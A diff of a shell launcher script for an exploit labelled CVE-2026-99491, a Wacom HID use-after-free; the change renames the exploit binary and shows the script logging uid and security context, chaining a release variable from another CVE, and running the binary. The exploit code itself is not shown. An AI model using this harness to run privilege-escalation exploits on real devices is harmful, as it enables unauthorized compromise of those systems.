@@ -12,7 +12,7 @@ log "[*] CVE-2026-99491 (Wacom HID UAF)"
 log "[*] uname=$(uname -r)"
 log "[*] uid=$(id -u) ctx=$(cat /proc/self/attr/current 2>/dev/null || echo unknown)"
 
-if [ ! -x "$D/s26u_99491" ]; then
+if [ ! -x "$D/99491_engine" ]; then
   log "FAIL=missing_binary"
   exit 1
 fi
@@ -158,8 +158,8 @@ if [ -n "${CVE98260_RELEASE:-}" ]; then
   export CVE99491_RELEASE="$CVE98260_RELEASE"
 fi
 
-chmod 755 "$D/s26u_99491" 2>/dev/null || true
-"$D/s26u_99491" 2>&1
+chmod 755 "$D/99491_engine" 2>/dev/null || true
+"$D/99491_engine" 2>&1
 rc=$?
 if [ $rc -ne 0 ]; then
   log "FAIL=exploit_rc_$rc"
